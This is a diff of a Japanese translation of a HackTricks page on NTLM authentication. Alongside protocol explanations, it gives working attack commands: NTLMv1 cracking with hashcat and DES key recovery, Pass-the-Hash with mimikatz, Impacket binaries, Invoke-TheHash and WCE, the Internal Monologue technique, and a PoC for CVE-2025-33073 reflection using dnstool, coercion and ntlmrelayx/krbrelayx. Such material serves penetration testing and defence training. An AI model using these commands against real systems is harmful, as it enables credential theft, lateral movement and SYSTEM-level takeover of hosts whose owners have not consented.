@@ -3,42 +3,42 @@
 {{#include ../../banners/hacktricks-training.md}}
 
 
-## 基本情報
+## <span class="translation-source-anchor" id="basic-information"></span>基本情報
 
-**Windows XP と Server 2003** が稼働している環境では、LM（Lan Manager）ハッシュが使用されますが、簡単に侵害されることが広く知られています。特定の LM ハッシュ `AAD3B435B51404EEAAD3B435B51404EE` は、LM が使用されていないことを示し、空文字列のハッシュを表します。
+**Windows XP および Server 2003**が稼働している環境では、LM（Lan Manager）ハッシュが使用されますが、これらは簡単に解読されることが広く知られています。特定のLMハッシュである`AAD3B435B51404EEAAD3B435B51404EE`は、LMが使用されていないことを示し、空文字列のハッシュを表します。
 
-デフォルトでは、**Kerberos** 認証プロトコルが主に使用されます。NTLM（NT LAN Manager）は、Active Directory が存在しない、ドメインが存在しない、設定ミスにより Kerberos が機能しない、有効なホスト名ではなく IP アドレスを使って接続しようとした場合など、特定の状況で使用されます。
+既定では、**Kerberos**認証プロトコルが主な認証方法として使用されます。特定の状況では、NTLM（NT LAN Manager）が使用されます。たとえば、Active Directoryがない場合、ドメインが存在しない場合、設定不備によりKerberosが機能しない場合、または有効なホスト名ではなくIPアドレスを使って接続しようとした場合です。
 
-ネットワークパケットに **「NTLMSSP」** ヘッダーが含まれていれば、NTLM 認証プロセスが行われていることを示します。
+ネットワークパケットに **「NTLMSSP」** ヘッダーが含まれている場合、NTLM認証が行われていることを示します。
 
-認証プロトコル LM、NTLMv1、NTLMv2 は、`%windir%\Windows\System32\msv1\_0.dll` にある特定の DLL によってサポートされています。
+認証プロトコル（LM、NTLMv1、NTLMv2）は、`%windir%\Windows\System32\msv1\_0.dll`にある特定のDLLによってサポートされています。
 
-**要点**:
+**要点**：
 
-- LM ハッシュは脆弱です。空の LM ハッシュ（`AAD3B435B51404EEAAD3B435B51404EE`）は、LM が使用されていないことを示します。
-- デフォルトの認証方法は Kerberos で、NTLM は特定の条件下でのみ使用されます。
-- NTLM 認証パケットは「NTLMSSP」ヘッダーで識別できます。
-- LM、NTLMv1、NTLMv2 プロトコルは、システムファイル `msv1\_0.dll` によってサポートされています。
+- LMハッシュには脆弱性があり、空のLMハッシュ（`AAD3B435B51404EEAAD3B435B51404EE`）はLMが使用されていないことを示します。
+- 既定の認証方法はKerberosで、NTLMは特定の条件下でのみ使用されます。
+- NTLM認証パケットは、「NTLMSSP」ヘッダーによって識別できます。
+- LM、NTLMv1、NTLMv2の各プロトコルは、システムファイル`msv1\_0.dll`によってサポートされています。
 
-## LM、NTLMv1、NTLMv2
+## <span class="translation-source-anchor" id="lm-ntlmv1-and-ntlmv2"></span>LM、NTLMv1、NTLMv2
 
-使用するプロトコルの確認と設定ができます。
+使用するプロトコルを確認および設定できます：
 
 ### GUI
 
-_secpol.msc_ を実行 -> Local policies -> Security Options -> Network Security: LAN Manager authentication level。レベルは 6 段階（0 から 5）あります。
+_secpol.msc_ を実行し、［ローカル ポリシー］->［セキュリティ オプション］->［ネットワーク セキュリティ: LAN Manager 認証レベル］を開きます。レベルは0から5までの6段階です。
 
-![LM、NTLMv1、NTLMv2 - GUI: secpol.msc を実行 - Local policies - Security Options - Network Security: LAN Manager authentication level。レベルは 6 段階（0 から 5）あります](<../../images/image (919).png>)
+![LM、NTLMv1、NTLMv2 - GUI：secpol.mscを実行 - ローカル ポリシー - セキュリティ オプション - ネットワーク セキュリティ: LAN Manager 認証レベル。レベルは0から5までの6段階](<../../images/image (919).png>)
 
-### Registry
+### <span class="translation-source-anchor" id="registry"></span>レジストリ
 
-これにより、レベル 5 が設定されます。
+これにより、レベル5に設定されます：
 
 ```
 reg add HKLM\SYSTEM\CurrentControlSet\Control\Lsa\ /v lmcompatibilitylevel /t REG_DWORD /d 5 /f
 ```
 
-可能な値：
+設定可能な値：
 
 ```
 0 - Send LM & NTLM responses
@@ -49,56 +49,56 @@ reg add HKLM\SYSTEM\CurrentControlSet\Control\Lsa\ /v lmcompatibilitylevel /t RE
 5 - Send NTLMv2 response only, refuse LM & NTLM
 ```
 
-## 基本的なNTLMドメイン認証スキーム
+## <span class="translation-source-anchor" id="basic-ntlm-domain-authentication-scheme"></span>基本的なNTLMドメイン認証方式
 
-1. **ユーザー**が**認証情報**を入力する
-2. クライアントマシンが**ドメイン名**と**ユーザー名**を含む**認証リクエストを送信する**
-3. **サーバー**が**チャレンジ**を送信する
-4. **クライアント**がパスワードのハッシュを鍵として**チャレンジを暗号化**し、レスポンスとして送信する
-5. **サーバー**は**ドメイン名、ユーザー名、チャレンジ、レスポンス**を**ドメインコントローラー**に送信する。Active Directoryが構成されて**いない**場合、またはドメイン名がサーバー名と同じ場合、認証情報は**ローカルで検証される**。
-6. **ドメインコントローラーがすべて正しいかを確認し**、情報をサーバーに送信する
+1. **ユーザー**が自分の**資格情報**を入力します
+2. クライアントマシンが**認証要求を送信**し、**ドメイン名**と**ユーザー名**を送信します
+3. **サーバー**が**チャレンジ**を送信します
+4. **クライアントは**パスワードのハッシュを鍵として**チャレンジ**を暗号化し、応答として送信します
+5. **サーバーは** **ドメインコントローラー**に**ドメイン名、ユーザー名、チャレンジ、応答**を送信します。Active Directoryが構成されて**いない**場合、またはドメイン名がサーバー名と同じ場合、資格情報は**ローカルで検証**されます。
+6. **ドメインコントローラーはすべてが正しいかを確認し**、その情報をサーバーに送信します
 
-**サーバー**と**ドメインコントローラー**は、Netlogonサーバーを介して**セキュアチャネル**を作成できる。ドメインコントローラーはサーバーのパスワードを知っているため（パスワードは**NTDS.DIT**データベース内にある）。
+**サーバー**と**ドメインコントローラー**は、ドメインコントローラーがサーバーのパスワード（**NTDS.DIT**データベース内に保存されています）を知っているため、**Netlogon**サーバー経由で**セキュアチャネル**を確立できます。
 
-### ローカルNTLM認証スキーム
+### <span class="translation-source-anchor" id="local-ntlm-authentication-scheme"></span>ローカルNTLM認証方式
 
-認証の仕組みは**前述のものと同じだが**、**サーバー**は認証を試みているユーザーのハッシュを**SAM**ファイル内に保持している。そのため、ドメインコントローラーに問い合わせる代わりに、**サーバー自身が**ユーザーの認証可否を確認する。
+認証の仕組みは**前述と同じですが**、**サーバー**は**SAM**ファイル内に、認証を試みるユーザーの**ハッシュ**を保持しています。そのため、ドメインコントローラーに問い合わせる代わりに、**サーバー自身が**ユーザーを認証できるかどうかを確認します。
 
-### NTLMv1チャレンジ
+### <span class="translation-source-anchor" id="ntlmv1-challenge"></span>NTLMv1チャレンジ
 
-**チャレンジは8バイト**、レスポンスは**24バイト**の長さである。
+**チャレンジの長さは8バイト**で、**応答の長さは24バイト**です。
 
-**NTハッシュ（16バイト）**を**7バイトずつ3つの部分**に分割する（7B + 7B + (2B+0x00\*5)）。**最後の部分はゼロで埋められる**。次に、各部分を使って**チャレンジ**を個別に**暗号化**し、暗号化された**結果の**バイト列を**連結**する。合計：8B + 8B + 8B = 24バイト。
+**NTハッシュ（16バイト）** を**7バイトずつ3つの部分**に分割します（7B + 7B + （2B+0x00\*5））。**最後の部分はゼロで埋められます**。次に、**チャレンジ**を各部分で**個別に暗号化**し、暗号化された**結果の**バイト列を**連結**します。合計：8B + 8B + 8B = 24バイト。
 
-**問題点**:
+**問題点**：
 
-- **ランダム性**が不足している
-- 3つの部分を個別に**攻撃**してNTハッシュを特定できる
+- **ランダム性**の欠如
+- 3つの部分は、NTハッシュを特定するために**個別に攻撃できます**
 - **DESは解読可能**
-- 3番目の鍵は常に**5つのゼロ**で構成される。
-- **同じチャレンジ**を使うと、**レスポンス**も**同じ**になる。そのため、被害者に "**1122334455667788**" という文字列を**チャレンジ**として送信させ、事前計算済みのrainbow tableを使ってレスポンスを攻撃できる。
+- 3番目の鍵は常に**5つのゼロ**で構成されます。
+- **同じチャレンジ**を使うと、**応答**も**同じ**になります。そのため、被害者への**チャレンジ**として「**1122334455667788**」という文字列を送り、**事前計算済みのレインボーテーブル**を使って応答を攻撃できます。
 
-### NTLMv1攻撃
+### <span class="translation-source-anchor" id="ntlmv1-attack"></span>NTLMv1攻撃
 
-Unconstrained delegationは現代の環境ではあまり一般的ではないが、アクセス可能な**Print Spoolerサービス**を悪用して、そのようなホストへの認証を強制できる場合がある。
+制約なしの委任は現代の環境ではあまり一般的ではありませんが、アクセス可能な**Print Spoolerサービス**を悪用して、そのようなホストへの認証を強制できる場合があります。
 
-AD上ですでに保有している認証情報やセッションを悪用し、**プリンターに、管理下にあるホストへの認証を要求させる**ことができる。その後、`metasploit auxiliary/server/capture/smb` または `responder` を使い、**認証チャレンジを1122334455667788に設定**して認証試行をキャプチャする。認証に**NTLMv1**が使われていれば、**クラックできる**。\
-`responder` を使う場合は、認証を**ダウングレード**するためにフラグ `--lm` の使用を試すことができる。\
-_この手法では、認証にNTLMv1を使用する必要がある（NTLMv2は使用できない）。_
+AD上ですでに利用できる認証情報やセッションを悪用して、プリンターに**認証を要求させ**、**自分が制御するホスト**に対して認証させることができます。次に、`metasploit auxiliary/server/capture/smb`または`responder`を使用して、**認証チャレンジを1122334455667788に設定**し、認証試行をキャプチャします。それが**NTLMv1**を使用して行われた場合、**解読できます**。\
+`responder`を使用している場合は、**フラグ`--lm`を使用して**、**認証**を**ダウングレード**してみてください。\
+_この手法では、NTLMv1を使用して認証する必要があります（NTLMv2は使用できません）。_
 
-認証時にプリンターがコンピューターアカウントを使うことを覚えておこう。コンピューターアカウントには**長くランダムなパスワード**が設定されているため、一般的な**辞書**ではおそらくクラックできない。しかし、**NTLMv1**認証では**DES**が使われる（[詳しい情報はこちら](#ntlmv1-challenge)）。そのため、DESのクラックに特化したサービスを利用すればクラックできる（例：[https://crack.sh/](https://crack.sh) または [https://ntlmv1.com/](https://ntlmv1.com)）。
+プリンターは認証時にコンピューターアカウントを使用することを覚えておいてください。コンピューターアカウントには**長くランダムなパスワード**が設定されているため、一般的な**辞書**を使っても**おそらく解読できません**。ただし、**NTLMv1**認証では**DESが使用されます**（[詳細はこちら](#ntlmv1-challenge)）。そのため、DESの解読に特化したサービスを使えば解読できます（たとえば、[https://crack.sh/](https://crack.sh)や[https://ntlmv1.com/](https://ntlmv1.com)を利用できます）。
 
-### hashcatを使ったNTLMv1攻撃
+### <span class="translation-source-anchor" id="ntlmv1-attack-with-hashcat"></span>Hashcatを使ったNTLMv1攻撃
 
-NTLMv1は、キャプチャしたNTLMv1メッセージをHashcatに適した形式に変換する[NTLMv1 Multi Tool](https://github.com/evilmog/ntlmv1-multi)を使って攻撃することもできる。<sup>[[1]](#references)</sup>
+NTLMv1は[NTLMv1 Multi Tool](https://github.com/evilmog/ntlmv1-multi)を使って攻撃することもできます。このツールは、取得したNTLMv1メッセージをHashcatに適した形式に変換します。<sup>[[1]](#references)</sup>
 
-コマンドは、
+次のコマンドを実行すると
 
 ```bash
 python3 ntlmv1.py --ntlmv1 hashcat::DUSTIN-5AA37877:76365E2D142B5612980C67D057EB9EFEEE5EF6EB6FF6E04D:727B4E35F947129EA52B9CDEDAE86934BB23EF89F50FC595:1122334455667788
 ```
 
-以下のように出力されます：
+以下のように出力されます。
 
 ```bash
 ['hashcat', '', 'DUSTIN-5AA37877', '76365E2D142B5612980C67D057EB9EFEEE5EF6EB6FF6E04D', '727B4E35F947129EA52B9CDEDAE86934BB23EF89F50FC595', '1122334455667788']
@@ -126,20 +126,20 @@ To Crack with crack.sh use the following token
 NTHASH:727B4E35F947129EA52B9CDEDAE86934BB23EF89F50FC595
 ```
 
-ファイルに書き込む内容と、希望するファイル名を送ってください。
+次の内容でファイルを作成します。
 
 ```bash
 727B4E35F947129E:1122334455667788
 A52B9CDEDAE86934:1122334455667788
 ```
 
-hashcatを実行してください（そうしないと数日かかるため、hashtopolisなどのツールを使った分散実行が最適です）。
+Hashcatを実行します（hashtopolisなどのツールを使って分散処理するのが最適です）。そうしないと、完了までに数日かかります。
 
 ```bash
 ./hashcat -m 14000 -a 3 -1 charsets/DES_full.charset --hex-charset hashes.txt ?1?1?1?1?1?1?1?1
 ```
 
-この場合、これのパスワードが password だと分かっているので、デモ用に少しズルをします。
+この例ではパスワードがpasswordだと分かっているため、デモ用に答えを使って進めます。
 
 ```bash
 python ntlm-to-des.py --ntlm b4b9b02e6f09a9bd760f388b67351e2b
@@ -150,7 +150,7 @@ echo b55d6d04e67926>>des.cand
 echo bcba83e6895b9d>>des.cand
 ```
 
-ここでは、hashcat-utilitiesを使用して、解読済みのDESキーをNTLMハッシュの一部に変換する必要があります:
+次に、hashcat-utilitiesを使って、解読したDESキーをNTLMハッシュの各部分に変換します。
 
 ```bash
 ./hashcat-utils/src/deskey_to_ntlm.pl b55d6d05e7792753
@@ -160,7 +160,7 @@ b4b9b02e6f09a9 # this is part 1
 bd760f388b6700 # this is part 2
 ```
 
-最後の部分です：
+最後の部分です。
 
 ```bash
 ./hashcat-utils/src/ct3_to_ntlm.bin BB23EF89F50FC595 1122334455667788
@@ -168,28 +168,28 @@ bd760f388b6700 # this is part 2
 586c # this is the last part
 ```
 
-これらを組み合わせます:
+それらを結合します。
 
 ```bash
 NTHASH=b4b9b02e6f09a9bd760f388b6700586c
 ```
 
-### NTLMv2 Challenge
+### <span class="translation-source-anchor" id="ntlmv2-challenge"></span>NTLMv2チャレンジ
 
-**チャレンジの長さは8バイト**で、**2つのレスポンスが送信されます**。1つは**24バイト**で、**もう1つ**の長さは可変です。
+**チャレンジの長さは8バイト**で、**2つの応答が送信されます**。一方は**24バイト**で、もう**一方**の長さは**可変**です。
 
-**最初のレスポンス**は、**クライアントとドメイン**で構成される**文字列**を**キー**として**NT hash**の**MD4 hash**を使用し、**HMAC_MD5**で暗号化して作成します。次に、その**結果**を**キー**として、**チャレンジ**を**HMAC_MD5**で暗号化します。これに、8バイトのクライアントチャレンジを追加します。合計: 24 B。
+**最初の応答**は、**クライアントとドメイン**で構成される**文字列**を、**HMAC_MD5**で暗号化して生成され、**NTハッシュ**の**MD4ハッシュ**を**キー**として使用します。次に、その**結果**を**キー**として、**チャレンジ**を**HMAC_MD5**で暗号化します。これに**8バイトのクライアントチャレンジが追加されます**。合計：24バイト。
 
-**2つ目のレスポンス**は、**複数の値**（新しいクライアントチャレンジ、**リプレイ攻撃**を防ぐための**タイムスタンプ**など）を使用して作成されます。
+**2つ目の応答**は、**複数の値**（新しいクライアントチャレンジや、**リプレイ攻撃**を防ぐための**タイムスタンプ**など）を使って生成されます。
 
-**認証に成功した通信を含むPCAP**がある場合は、ドメイン、ユーザー名、サーバーチャレンジ、NTLMv2レスポンスを抽出し、Hashcat用にキャプチャを整形して、モード `5600` を使ってパスワードの復元を試みてください。保存されている実践的な手順ではパケットフィールドの抽出方法が説明されており、Hashcatのサンプルでは現在受け付けられる形式が示されています。<sup>[[2]](#references)[[7]](#references)</sup>
+**認証交換に成功したパケットを含むPCAP**がある場合は、ドメイン、ユーザー名、サーバーチャレンジ、NTLMv2応答を抽出し、キャプチャをHashcat用に整形して、モード`5600`でパスワードの復元を試みてください。アーカイブされた実践的な手順書にはパケットフィールドの抽出手順が掲載されています。一方、Hashcatの例では現在受け入れられる形式が定義されています。<sup>[[2]](#references)[[7]](#references)</sup>
 
-## Pass-the-Hash
+## <span class="translation-source-anchor" id="pass-the-hash"></span>パス・ザ・ハッシュ
 
-**被害者のhashを入手したら**、それを使って被害者に**なりすます**ことができます。\
-そのhashを使ってNTLM認証を**実行する****ツール**を使用する必要があります。あるいは、新しい**sessionlogon**を作成し、そのhashを**LSASS**に**注入**することもできます。そうすれば、NTLM認証が**実行されるたびに**そのhashが使われます。mimikatzが行うのは後者です。
+**被害者のハッシュを取得したら**、それを使って**なりすます**ことができます。\
+その**ハッシュ**を使って**NTLM認証を** **実行**する**ツール**を使うか、**あるいは**新しい**sessionlogon**を作成し、その**ハッシュ**を**LSASS**内に**注入**することもできます、そうすれば、**NTLM認証が実行されるたびに**、その**ハッシュが使用されます。** 後者の方法はmimikatzが行うものです。
 
-**Computer accountを使ってもPass-the-Hash攻撃を実行できることを忘れないでください。**
+**コンピューターアカウントを使っても、Pass-the-Hash攻撃を実行できることを忘れないでください。**
 
 ### **Mimikatz**
 
@@ -199,20 +199,20 @@ NTHASH=b4b9b02e6f09a9bd760f388b6700586c
 Invoke-Mimikatz -Command '"sekurlsa::pth /user:username /domain:domain.tld /ntlm:NTLMhash /run:powershell.exe"'
 ```
 
-これは現在のローカルユーザーとしてプロセスを起動し、LSASSは指定された資格情報をアウトバウンドネットワークログオンに関連付けます。これにより、平文パスワードを知らなくても、`runas /netonly`と同様に指定したユーザーとしてネットワークリソースにアクセスできます。
+これは現在のローカルユーザーとしてプロセスを起動し、LSASSは指定された資格情報を、そのユーザーによる送信ネットワークログオンに関連付けます。その後、`runas /netonly`と同様に、平文のパスワードを知らなくても、指定されたユーザーとしてネットワークリソースにアクセスできます。
 
-### linuxからのPass-the-Hash
+### <span class="translation-source-anchor" id="pass-the-hash-from-linux"></span>LinuxからのPass-the-Hash
 
-LinuxからPass-the-Hashを使って、Windowsマシン上でコード実行できます。\
-[**Impacket PsExecを使ったPass-the-Hashの実行例はこちら。**](../lateral-movement/psexec-and-winexec.md#impacket-psexecpy-psexec-like)
+LinuxからPass-the-Hashを使って、Windowsマシン上でコードを実行できます。\
+[**Impacket PsExecを使ったPass-the-Hashによる実行例をご覧ください。**](../lateral-movement/psexec-and-winexec.md#impacket-psexecpy-psexec-like)
 
-### ImpacketのWindowsコンパイル済みツール
+### <span class="translation-source-anchor" id="impacket-windows-compiled-tools"></span>ImpacketのWindows用コンパイル済みツール
 
-[ImpacketのWindows用バイナリはこちらからダウンロードできます](https://github.com/ropnop/impacket_static_binaries/releases/tag/0.9.21-dev-binaries)。
+[ImpacketのWindows用バイナリはこちらからダウンロード](https://github.com/ropnop/impacket_static_binaries/releases/tag/0.9.21-dev-binaries)できます。
 
 - **psexec_windows.exe** `C:\AD\MyTools\psexec_windows.exe -hashes ":b38ff50264b74508085d82c69794a4d8" svcadmin@dcorp-mgmt.my.domain.local`
 - **wmiexec.exe** `wmiexec_windows.exe -hashes ":b38ff50264b74508085d82c69794a4d8" svcadmin@dcorp-mgmt.dollarcorp.moneycorp.local`
-- **atexec.exe**（この場合はコマンドを指定する必要があります。cmd.exeとpowershell.exeは対話型シェルの取得には使えません）`C:\AD\MyTools\atexec_windows.exe -hashes ":b38ff50264b74508085d82c69794a4d8" svcadmin@dcorp-mgmt.dollarcorp.moneycorp.local 'whoami'`
+- **atexec.exe**（この場合はコマンドを指定する必要があります。対話型シェルを取得するには、cmd.exeとpowershell.exeは使用できません）`C:\AD\MyTools\atexec_windows.exe -hashes ":b38ff50264b74508085d82c69794a4d8" svcadmin@dcorp-mgmt.dollarcorp.moneycorp.local 'whoami'`
 - Impacketのバイナリはほかにもいくつかあります...
 
 ### Invoke-TheHash
@@ -245,76 +245,76 @@ Invoke-SMBEnum -Domain dollarcorp.moneycorp.local -Username svcadmin -Hash b38ff
 
 #### Invoke-TheHash
 
-この関数は、前述のモードを組み合わせます。**複数のホスト**を指定し、選択したターゲットを除外して、_SMBExec、WMIExec、SMBClient,_ または _SMBEnum_ を選択できます。_**Command**_ パラメーターを指定せずに **SMBExec** または **WMIExec** を選択した場合、十分な権限があるかどうかだけを確認します。
+この関数は前述の各モードを組み合わせたものです。**複数のホスト**を指定したり、特定のターゲットを除外したり、_SMBExec、WMIExec、SMBClient_ または _SMBEnum_ を選択したりできます。**SMBExec**または**WMIExec**を _**Command**_ パラメーターなしで選択した場合、十分な権限があるかどうかのみを確認します。
 
 ```
 Invoke-TheHash -Type WMIExec -Target 192.168.100.0/24 -TargetExclude 192.168.100.50 -Username Administ -ty    h F6F38B793DB6A94BA04A52F1D3EE92F0
 ```
 
-### [Evil-WinRM Pass the Hash](../../network-services-pentesting/5985-5986-pentesting-winrm.md#using-evil-winrm)
+### <span class="translation-source-anchor" id="evil-winrm-pass-the-hash"></span>[Evil-WinRMによるハッシュパス攻撃](../../network-services-pentesting/5985-5986-pentesting-winrm.md#using-evil-winrm)
 
-### Windows Credentials Editor (WCE)
+### <span class="translation-source-anchor" id="windows-credentials-editor-wce"></span>Windows Credentials Editor（WCE）
 
 **管理者として実行する必要があります**
 
-このツールはmimikatzと同じ処理を行います（LSASSメモリを変更します）。
+このツールは、mimikatzと同じ処理（LSASSメモリの変更）を行います。
 
 ```
 wce.exe -s <username>:<domain>:<hash_lm>:<hash_nt>
 ```
 
-### ユーザー名とパスワードを使った Windows の手動リモート実行
+### <span class="translation-source-anchor" id="manual-windows-remote-execution-with-username-and-password"></span>ユーザー名とパスワードを使った、手動でのWindowsリモート実行
 
 
 {{#ref}}
 ../lateral-movement/
 {{#endref}}
 
-## Windows ホストからの認証情報の抽出
+## <span class="translation-source-anchor" id="extracting-credentials-from-a-windows-host"></span>Windowsホストからの認証情報の抽出
 
-詳しくは、[**Windows 認証情報の窃取**](../stealing-credentials/README.md)を参照してください。
+詳しくは、[**Windows認証情報の窃取**](../stealing-credentials/README.md)をご覧ください。
 
-## Internal Monologue attack
+## <span class="translation-source-anchor" id="internal-monologue-attack"></span>Internal Monologue攻撃
 
-Internal Monologue Attack は、**LSASS プロセスと直接やり取りすることなく**、攻撃者が被害者のマシンから NTLM ハッシュを取得できる、ステルス性の高い認証情報抽出手法です。メモリからハッシュを直接読み取り、エンドポイントセキュリティソリューションや Credential Guard によって頻繁にブロックされる Mimikatz とは異なり、この攻撃では **Security Support Provider Interface (SSPI) を介した NTLM 認証パッケージ (MSV1_0) へのローカル呼び出し**を利用します。攻撃者はまず、NetNTLMv1 が許可されるように NTLM の設定（LMCompatibilityLevel、NTLMMinClientSec、RestrictSendingNTLMTraffic など）を**ダウングレード**します。次に、実行中のプロセスから取得した既存のユーザートークンを偽装し、既知のチャレンジを使った NetNTLMv1 レスポンスを生成するため、ローカルで NTLM 認証を実行します。<sup>[[4]](#references)</sup>
+Internal Monologue攻撃は、**LSASSプロセスと直接やり取りすることなく**、攻撃者が被害者のマシンからNTLMハッシュを取得できる、ステルス性の高い認証情報抽出手法です。メモリからハッシュを直接読み取るMimikatzは、エンドポイントセキュリティソリューションやCredential Guardによって頻繁にブロックされます。一方、この攻撃では、Security Support Provider Interface（SSPI）を介した**NTLM認証パッケージ（MSV1_0）へのローカル呼び出し**を利用します。まず攻撃者は、NetNTLMv1を使用できるように、**NTLMの設定をダウングレード**します（LMCompatibilityLevel、NTLMMinClientSec、RestrictSendingNTLMTrafficなど）。次に、実行中のプロセスから取得した既存のユーザートークンになりすまし、既知のチャレンジを使用してNetNTLMv1レスポンスを生成するため、ローカルでNTLM認証を実行します。<sup>[[4]](#references)</sup>
 
-これらの NetNTLMv1 レスポンスを取得すると、攻撃者は**事前計算済みのレインボーテーブル**を使って元の NTLM ハッシュをすばやく復元し、ラテラルムーブメントのための Pass-the-Hash 攻撃をさらに実行できます。重要なのは、Internal Monologue Attack がネットワークトラフィックを発生させず、コードをインジェクションせず、直接メモリダンプを実行しないためステルス性を保ち、Mimikatz などの従来の手法と比べて防御側による検知が困難な点です。
+これらのNetNTLMv1レスポンスを取得すると、攻撃者は**事前計算済みのレインボーテーブル**を使って元のNTLMハッシュをすばやく復元し、横展開のためのPass-the-Hash攻撃をさらに実行できます。重要なのは、Internal Monologue攻撃はネットワークトラフィックを生成せず、コードを注入せず、メモリを直接ダンプすることもないため、ステルス性を維持できる点です。そのため、Mimikatzなどの従来の手法と比べて、ディフェンダーによる検出が困難です。
 
-セキュリティポリシーによって NetNTLMv1 が強制的に無効化されている場合、攻撃者は NetNTLMv1 レスポンスを取得できない可能性があります。
+セキュリティポリシーによってNetNTLMv1が禁止されている場合、攻撃者はNetNTLMv1レスポンスを取得できない可能性があります。
 
-このケースに対応するため、Internal Monologue ツールは更新されました。`AcceptSecurityContext()` を使ってサーバートークンを動的に取得し、NetNTLMv1 が失敗した場合でも **NetNTLMv2 レスポンスを取得**できるようになっています。NetNTLMv2 のクラックははるかに困難ですが、限定的なケースではリレー攻撃やオフラインの総当たり攻撃につながる可能性があります。
+このケースに対応するため、Internal Monologueツールは更新されました。`AcceptSecurityContext()`を使用してサーバートークンを動的に取得し、NetNTLMv1に失敗した場合でも**NetNTLMv2レスポンスを取得**できるようになりました。NetNTLMv2の解読ははるかに困難ですが、限られたケースでは、リレー攻撃やオフラインの総当たり攻撃につながる可能性があります。
 
-PoC は **[https://github.com/eladshamir/Internal-Monologue](https://github.com/eladshamir/Internal-Monologue)** にあります。<sup>[[4]](#references)</sup>
+PoCは **[https://github.com/eladshamir/Internal-Monologue](https://github.com/eladshamir/Internal-Monologue)** にあります。<sup>[[4]](#references)</sup>
 
-## NTLM Relay と Responder
+## <span class="translation-source-anchor" id="ntlm-relay-and-responder"></span>NTLMリレーとResponder
 
-**これらの攻撃の実行方法については、こちらの詳細ガイドを参照してください:**
+**これらの攻撃の実行方法について、詳しいガイドはこちらをご覧ください：**
 
 
 {{#ref}}
 ../../generic-methodologies-and-resources/pentesting-network/spoofing-llmnr-nbt-ns-mdns-dns-and-wpad-and-relay-attacks.md
 {{#endref}}
 
-## ネットワークキャプチャからの NTLM チャレンジの解析
+## <span class="translation-source-anchor" id="parse-ntlm-challenges-from-a-network-capture"></span>ネットワークキャプチャからNTLMチャレンジを解析する
 
-[**https://github.com/mlgualtieri/NTLMRawUnHide**](https://github.com/mlgualtieri/NTLMRawUnHide)を**使用できます**。
+**使用できるものは** [**https://github.com/mlgualtieri/NTLMRawUnHide**](https://github.com/mlgualtieri/NTLMRawUnHide)です
 
-## シリアライズされた SPN を介した NTLM と Kerberos の *Reflection* (CVE-2025-33073)
+## <span class="translation-source-anchor" id="ntlm--kerberos-reflection-via-serialized-spns-cve-2025-33073"></span>シリアライズされたSPNを介したNTLMおよびKerberosの*リフレクション*（CVE-2025-33073）
 
-Windows には、ホストから発生した NTLM（または Kerberos）認証を**同じ**ホストに中継して SYSTEM 権限を取得する *Reflection* 攻撃を防ぐための、複数の緩和策が含まれています。  
+Windowsには、ホストから発生したNTLM（またはKerberos）認証を**同じ**ホストにリレーしてSYSTEM権限を取得する*リフレクション*攻撃を防ぐための、複数の緩和策が用意されています。  
 
-Microsoft は MS08-068 (SMB→SMB)、MS09-013 (HTTP→SMB)、MS15-076 (DCOM→DCOM) およびその後のパッチによって、公開されていた攻撃チェーンの大半を無効化しました。しかし **CVE-2025-33073** は、*マーシャリングされた*（シリアライズされた）ターゲット情報を含む Service Principal Name (SPN) を **SMB クライアントが切り詰める**仕組みを悪用すれば、保護を依然として回避できることを示しています。<sup>[[5]](#references)[[6]](#references)</sup>
+Microsoftは、MS08-068（SMB→SMB）、MS09-013（HTTP→SMB）、MS15-076（DCOM→DCOM）およびその後のパッチにより、公開されていた攻撃チェーンの大半を阻止しましたが、**CVE-2025-33073**は、*マーシャリングされた*（シリアル化された）ターゲット情報を含む**SMBクライアントのサービスプリンシパル名（SPN）の切り詰め処理**を悪用すれば、依然として保護を回避できることを示しています。<sup>[[5]](#references)[[6]](#references)</sup>
 
-### バグの要約
-1. 攻撃者は、マーシャリングされた SPN をラベルに埋め込んだ **DNS A レコード**を登録します。例:
+### <span class="translation-source-anchor" id="tldr-of-the-bug"></span>この脆弱性の要約
+1. 攻撃者は、マーシャリングされたSPNをラベルに埋め込んだ**DNS Aレコード**を登録します。例：
    `srv11UWhRCAAAAAAAAAAAAAAAAAAAAAAAAAAAAwbEAYBAAAA → 10.10.10.50`
-2. 被害者に、そのホスト名への認証を強制します（PetitPotam、DFSCoerce など）。
-3. SMB クライアントがターゲット文字列 `cifs/srv11UWhRCAAAAA…` を `lsasrv!LsapCheckMarshalledTargetInfo` に渡すと、`CredUnmarshalTargetInfo` の呼び出しによってシリアライズされた blob が**取り除かれ**、**`cifs/srv1`** が残ります。
-4. `msv1_0!SspIsTargetLocalhost`（または Kerberos の同等機能）は、ホスト名の短縮部分がコンピューター名 (`SRV1`) と一致するため、ターゲットを *localhost* と見なします。
-5. その結果、サーバーは `NTLMSSP_NEGOTIATE_LOCAL_CALL` を設定し、コンテキストに **LSASS の SYSTEM アクセストークン**を注入します（Kerberos の場合は SYSTEM とマークされたサブセッションキーが作成されます）。
-6. `ntlmrelayx.py` **または** `krbrelayx.py` でこの認証をリレーすると、同じホスト上で完全な SYSTEM 権限を取得できます。<sup>[[5]](#references)</sup>
+2. 被害者を誘導し、PetitPotamやDFSCoerceなどを使って、そのホスト名に対する認証を行わせます。
+3. SMBクライアントがターゲット文字列`cifs/srv11UWhRCAAAAA…`を`lsasrv!LsapCheckMarshalledTargetInfo`に渡すと、`CredUnmarshalTargetInfo`の呼び出しによってシリアル化されたデータが**取り除かれ**、**`cifs/srv1`** が残ります。
+4. `msv1_0!SspIsTargetLocalhost`（またはKerberosの同等機能）は、短縮されたホスト部分がコンピューター名（`SRV1`）と一致するため、ターゲットを*localhost*と判定します。
+5. その結果、サーバーは`NTLMSSP_NEGOTIATE_LOCAL_CALL`を設定し、**LSASSのSYSTEMアクセストークン**をコンテキストに注入します（Kerberosでは、SYSTEMのマークが付いたサブセッションキーが作成されます）。
+6. その認証を`ntlmrelayx.py` **または** `krbrelayx.py`でリレーすると、同じホスト上で完全なSYSTEM権限を取得できます。<sup>[[5]](#references)</sup>
 
-### 簡易 PoC
+### <span class="translation-source-anchor" id="quick-poc"></span>簡易PoC
 ```bash
 # Add malicious DNS record
 dnstool.py -u 'DOMAIN\\user' -p 'pass' 10.10.10.1 \
@@ -332,31 +332,31 @@ ntlmrelayx.py -t TARGET.DOMAIN.LOCAL -smb2support
 krbrelayx.py -t TARGET.DOMAIN.LOCAL -smb2support
 ```
 
-### パッチと緩和策
